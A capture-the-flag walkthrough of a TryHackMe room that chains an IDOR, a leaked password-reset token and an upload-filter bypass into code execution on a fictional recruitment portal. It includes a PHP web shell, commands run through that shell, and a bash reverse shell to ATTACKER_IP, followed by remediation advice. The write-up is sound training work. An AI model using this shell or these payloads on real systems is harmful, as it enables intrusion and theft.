@@ -1,0 +1,137 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Guided Pentest: Web — TryHackMe Write-up</title><style>
+body{max-width:720px;margin:40px auto;padding:0 20px;font-family:Georgia,'Times New Roman',serif;
+  font-size:19px;line-height:1.7;color:#242424;background:#fff}
+h1{font-size:2.1em;line-height:1.25;margin:0 0 .3em;font-weight:700;letter-spacing:-.02em}
+h2{font-size:1.5em;margin:1.8em 0 .5em;font-weight:700;letter-spacing:-.01em}
+h3{font-size:1.2em;margin:1.4em 0 .4em;font-weight:700}
+p{margin:0 0 1.1em}
+a{color:#1a73e8}
+ul,ol{margin:0 0 1.1em;padding-left:1.4em}
+li{margin:.25em 0}
+blockquote{margin:1.1em 0;padding:.6em 1em;border-left:3px solid #c7254e;background:#faf7f8;border-radius:0 4px 4px 0}
+blockquote p{margin:.25em 0;font-size:.95em}
+code{font-family:'SF Mono',Consolas,Menlo,monospace;font-size:.82em;background:#f2f3f5;
+  padding:.12em .4em;border-radius:4px;color:#c7254e}
+pre{background:#f6f8fa;border:1px solid #e2e5e9;border-radius:6px;padding:14px 16px;overflow:auto;margin:0 0 1.2em}
+pre code{background:none;color:#24292e;padding:0;font-size:.8em;line-height:1.55}
+figure{margin:1.6em 0;text-align:center}
+figure img{max-width:100%;border:1px solid #e2e5e9;border-radius:6px}
+figcaption{font-size:.8em;color:#6b6b6b;font-style:italic;margin-top:.5em}
+hr{border:none;text-align:center;margin:2em 0;color:#bbb}
+hr:after{content:"\00b7 \00b7 \00b7";letter-spacing:.4em}
+.meta{border-left:3px solid #1a73e8;background:#f5f8ff}
+.meta p{margin:.2em 0}
+</style></head><body><article>
+<h1>Guided Pentest: Web — TryHackMe Write-up</h1>
+<blockquote class="meta"><p><strong>Room:</strong> <a href="https://tryhackme.com/room/guidedpentestweb">Guided Pentest: Web</a></p><p><strong>Difficulty:</strong> Easy–Medium · <strong>Platform:</strong> TryHackMe AttackBox</p><p><strong>Tags:</strong> recon, IDOR, broken auth, file upload, RCE</p></blockquote>
+<p>A walkthrough of the <strong>Guided Pentest: Web</strong> room, where we assess a fictional recruitment platform called <strong>RecruitX</strong> and chain four separate web vulnerabilities into a full server compromise. No single bug here is catastrophic on its own — the lesson of the room is how an attacker stitches small weaknesses together into remote code execution.</p>
+<figure><img alt="The completed room, alongside the live RCE proof: `hostname` → `recruitx-prod` and the flag pulled from the box via the web shell." src="w1.jpg"><figcaption>The completed room, alongside the live RCE proof: `hostname` → `recruitx-prod` and the flag pulled from the box via the web shell.</figcaption></figure>
+<p>The scenario: we’ve been engaged to perform a black-box penetration test of <strong>RecruitX</strong>, an internal recruitment portal. The client wants to know whether a low-privileged user — or an unauthenticated attacker — can escalate their way to full control of the application server. Deploy the target machine and fire up the AttackBox (or connect over the VPN with your own Kali box), and give the box a minute or two to boot before you start scanning.</p>
+<p>Throughout this write-up the target is referred to as <code>MACHINE_IP</code> — swap in your own deployed instance’s address as you follow along.</p>
+<hr>
+<h2>Reconnaissance</h2>
+<p>Every engagement starts the same way: find out what’s actually running before touching anything. We begin with a full TCP port scan with service and default-script detection.</p>
+<pre><code>nmap -sV -sC -p- MACHINE_IP</code></pre>
+<p>The scan reveals four interesting services:</p>
+<ul><li><code>22/tcp</code> — ssh — OpenSSH 9.6p1</li><li><code>80/tcp</code> — http — Apache httpd 2.4.58 (Ubuntu), the RecruitX app</li><li><code>3306/tcp</code> — mysql — MySQL</li><li><code>8080/tcp</code> — http — Apache default page</li></ul>
+<p>The primary web app lives on port 80. Let’s confirm the stack with a quick header grab:</p>
+<pre><code>curl -I http://MACHINE_IP
+HTTP/1.1 200 OK
+Server: Apache/2.4.58 (Ubuntu)
+Set-Cookie: PHPSESSID=...; path=/
+Content-Type: text/html; charset=UTF-8</code></pre>
+<p>The <code>Server</code> banner and the <code>PHPSESSID</code> cookie together tell us we’re looking at a classic <strong>LAMP stack</strong> — Linux, Apache, MySQL, and PHP. That means PHP files are our content of interest, so we direct our content discovery accordingly.</p>
+
+<hr>
+<h2>Enumeration</h2>
+<p>With the stack identified, we map the application’s surface with a content-discovery scan, forcing <code>.php</code> extensions:</p>
+<pre><code>gobuster dir -u http://MACHINE_IP \
+  -w /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt \
+  -x php</code></pre>
+<p>Gobuster uncovers the full surface of the application:</p>
+<pre><code>/index.php        (Status: 200)
+/login.php        (Status: 200)
+/jobs.php         (Status: 200)
+/register.php     (Status: 200)
+/reset.php        (Status: 200)
+/profile.php      (Status: 302)
+/dashboard.php    (Status: 302)
+/admin            (Status: 301)
+/api              (Status: 301)
+/uploads          (Status: 301)
+/includes         (Status: 301)
+/config           (Status: 301)
+/data             (Status: 301)
+/test             (Status: 301)</code></pre>
+<p>Several of these are juicy: an <code>/admin</code> area, an <code>/api</code> directory, an <code>/uploads</code> folder, and a password <code>reset.php</code> page. Browsing to the API root leaks its own structure:</p>
+<pre><code>curl http://MACHINE_IP/api/
+{&quot;endpoints&quot;:[&quot;/api/user&quot;,&quot;/api/jobs&quot;,&quot;/api/applications&quot;]}</code></pre>
+<p>That index listing is an information-disclosure issue in its own right — the API is happily advertising every endpoint it exposes. We’ll come back to <code>/api/user</code> shortly. To interact with the app as a normal user, register an account; for this walkthrough we use the test credentials <code>testuser@fake.thm</code> / <code>Password123</code>.</p>
+
+<hr>
+<h2>Insecure Direct Object Reference (IDOR)</h2>
+<p>Logged in as our test user, we land on the profile page. The URL immediately catches the eye — <code>http://MACHINE_IP/profile.php?id=6</code>. Our account is <code>id=6</code>. The object we’re viewing is selected directly by a request parameter with no authorization check tying that ID to our session — a textbook <strong>IDOR</strong>. Let’s try walking the ID down to <code>1</code>:</p>
+<pre><code>curl -s -b &quot;PHPSESSID=&lt;your-session-cookie&gt;&quot; \
+  &quot;http://MACHINE_IP/profile.php?id=1&quot;</code></pre>
+<p>The page cheerfully returns another user’s profile — <strong>Sarah Mitchell</strong> (<code>s.mitchell@recruitx.thm</code>), whose role is listed as <strong>administrator</strong>. We’ve just read an admin’s details as a brand-new, unprivileged user.</p>
+<p>It gets worse. Remember the <code>/api/user</code> endpoint the API advertised? It doesn’t even require a session:</p>
+<pre><code>curl -s &quot;http://MACHINE_IP/api/user?id=1&quot;
+{&quot;id&quot;:1,&quot;name&quot;:&quot;Sarah Mitchell&quot;,&quot;email&quot;:&quot;s.mitchell@recruitx.thm&quot;,&quot;role&quot;:&quot;administrator&quot;,...}
+curl -s &quot;http://MACHINE_IP/api/user?id=2&quot;
+{&quot;id&quot;:2,&quot;name&quot;:&quot;James Crawford&quot;,&quot;email&quot;:&quot;j.crawford@recruitx.thm&quot;,&quot;role&quot;:&quot;hiring_manager&quot;,...}</code></pre>
+<p>So the same broken access control exists in <em>two</em> places — the web UI and the unauthenticated API. We now have a full roster of valid users, their email addresses, and their roles. The administrator account (<code>s.mitchell@recruitx.thm</code>) is our next target.</p>
+
+<hr>
+<h2>Weak Password Reset</h2>
+<p>We know the admin’s email, but not their password. The <code>/reset.php</code> page is where things fall apart for the application. A normal reset flow emails a secret token to the account owner. RecruitX instead <strong>returns the token directly in the HTTP response</strong>. Request a reset for the administrator:</p>
+<pre><code>curl -s -X POST http://MACHINE_IP/reset.php \
+  --data &quot;email=s.mitchell@recruitx.thm&quot;</code></pre>
+<p>When intercepted in Burp Suite (or simply read from the rendered page), the response contains the reset token in plain sight:</p>
+<pre><code>HTTP/1.1 200 OK
+...
+
+Your reset token is: 784512</code></pre>
+<p>The token is a <strong>6-digit number</strong> — which is both disclosed to us <em>and</em> trivially brute-forceable even if it weren’t. With the token in hand, we build the reset URL and set a new password:</p>
+<pre><code>http://MACHINE_IP/reset.php?token=784512&amp;email=s.mitchell@recruitx.thm</code></pre>
+<p>The reset form takes <code>new_password</code> and <code>confirm_password</code> fields. Submit a password of our choosing, then log in at <code>/login.php</code> as <code>s.mitchell@recruitx.thm</code>. The dashboard now greets us as an <strong>administrator</strong>. We’ve gone from a throwaway test account to full admin access by combining the IDOR (to learn the target email) with the broken reset flow (to seize the account).</p>
+
+<hr>
+<h2>Admin Panel Access</h2>
+<p>As the administrator, the previously <code>302</code>-redirecting <code>/admin/</code> area is now fully accessible. Inside it is a document upload feature at <code>http://MACHINE_IP/admin/upload.php</code>. The form is meant for candidate documents — PDFs, DOCX files, and images. Inspecting the page source shows the file input restricts extensions with the HTML <code>accept</code> attribute:</p>
+<pre><code>&lt;input type=&quot;file&quot; name=&quot;document&quot; accept=&quot;.pdf,.docx,.png,.jpg&quot;&gt;</code></pre>
+<p>But <code>accept</code> is a <strong>client-side hint only</strong> — it controls what the file picker shows the user, nothing more. It’s no security boundary; we can craft our own request with any file we like.</p>
+<p>Testing the server-side filter in Burp, we find it does reject some extensions: uploading <code>shell.php</code> or <code>shell.txt</code> is blocked. However, the filter is a <strong>blocklist</strong>, and it’s incomplete. Apache on this box is configured to execute <code>.phtml</code> files as PHP, and <code>.phtml</code> is <em>not</em> on the blocklist. A file named <code>shell.phtml</code> sails straight through. Uploaded files land in <code>http://MACHINE_IP/uploads/documents/</code>.</p>
+
+<hr>
+<h2>Remote Code Execution</h2>
+<p>With a server-side filter bypass and a known upload path, the finish line is a web shell. Create a minimal command-execution shell as <code>shell.phtml</code>:</p>
+<pre><code>&lt;?php if(isset($_GET[&#x27;cmd&#x27;])){echo &quot;&lt;pre&gt;&quot;.shell_exec($_GET[&#x27;cmd&#x27;]).&quot;&lt;/pre&gt;&quot;;} ?&gt;</code></pre>
+<p>Upload it through <code>/admin/upload.php</code> (intercepting in Burp if the UI’s <code>accept</code> filter gives you trouble selecting the file), then invoke it with a command:</p>
+<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=id&quot;
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+<p>We have code execution as the <strong>www-data</strong> web server user. Grab the flag and confirm the hostname (both visible in the terminal screenshot above):</p>
+<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=cat%20/var/www/flag.txt&quot;
+THM{ch41n3d_vulns_4r3_d3v4st4t1ng}
+curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=hostname&quot;
+recruitx-prod</code></pre>
+<p>A GET-parameter web shell is noisy and fragile, so in a real engagement we’d upgrade to an interactive reverse shell. Start a listener on the attacker box with <code>nc -lvnp 4444</code>, then trigger a URL-encoded bash reverse-shell payload through the web shell (substituting your AttackBox IP):</p>
+<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=$(python3 -c &#x27;import urllib.parse;print(urllib.parse.quote(&quot;bash -c \&quot;bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1\&quot;&quot;))&#x27;)&quot;</code></pre>
+
+<hr>
+<h2>The Attack Chain</h2>
+<p>The whole point of the room is to step back and see how we got here. We never found a single “game over” vulnerability. Instead we chained <strong>four distinct weaknesses</strong>, each fairly minor alone:</p>
+<ol><li><strong>IDOR</strong> on user profiles <em>and</em> the API (<code>/profile.php?id=</code> and <code>/api/user?id=</code>) — let us enumerate every user and learn the administrator’s email.</li><li><strong>Password reset token exposed in the HTTP response</strong> — let us hijack the admin account without ever touching their inbox.</li><li><strong>Incomplete file-extension blocklist</strong> on the admin upload — let us plant executable code via <code>.phtml</code>.</li><li><strong>API endpoint disclosure</strong> (<code>/api/</code> index listing) — handed us the map of the API attack surface for free.</li></ol>
+<p>No one of these hands you the server. Chained together, they take you from <em>unauthenticated stranger</em> to <em>root-of-the-webapp</em> code execution. That’s the mindset the room is teaching: attackers think in chains, not in isolated findings.</p>
+<h3>Remediation</h3>
+<ul><li><strong>IDOR:</strong> enforce server-side authorization on every object access — verify the session user is actually permitted to read the requested <code>id</code>, don’t trust the parameter.</li><li><strong>Password reset:</strong> deliver tokens <em>only</em> by email, never in the response body, and make them long and unpredictable (≥ 32 random characters), single-use, and time-limited.</li><li><strong>File upload:</strong> use an <strong>allowlist</strong> of permitted extensions (not a blocklist), validate the real MIME type/content, rename uploads, and store them <strong>outside the web root</strong> so they can’t be executed.</li><li><strong>API disclosure:</strong> disable the API index listing and require authentication/authorization on every endpoint.</li></ul>
+
+<hr>
+<h2>Conclusion</h2>
+<p>RecruitX is a compact but realistic lesson in defense-in-depth failure. Each developer who shipped one of these bugs could reasonably have thought it was “only a small issue” — a leaky profile page, a convenient reset flow, a quick upload filter. Strung together, those small issues became a full compromise and a root-of-the-app shell. Two takeaways to carry out of the room:</p>
+<ul><li><strong>Think like an attacker.</strong> Don’t triage findings in isolation — ask what each one <em>enables next</em>. The value of the IDOR wasn’t the leaked names; it was the email that unlocked the reset flow.</li><li><strong>Report like a consultant.</strong> Lead with the chain and its business impact (full server compromise), then break out the individual findings with concrete, prioritized remediation. That’s what turns a list of bugs into something an engineering team can actually act on.</li></ul>
+<figure><img alt="Room completed — all eight tasks solved, recon through full RCE." src="w2.jpg"><figcaption>Room completed — all eight tasks solved, recon through full RCE.</figcaption></figure>
+<figure><img alt="Every task in the room answered — recon through full RCE and the attack-chain debrief." src="w3.jpg"><figcaption>Every task in the room answered — recon through full RCE and the attack-chain debrief.</figcaption></figure>
+<p>Thanks for reading — and happy hacking.</p>
+</article></body></html>
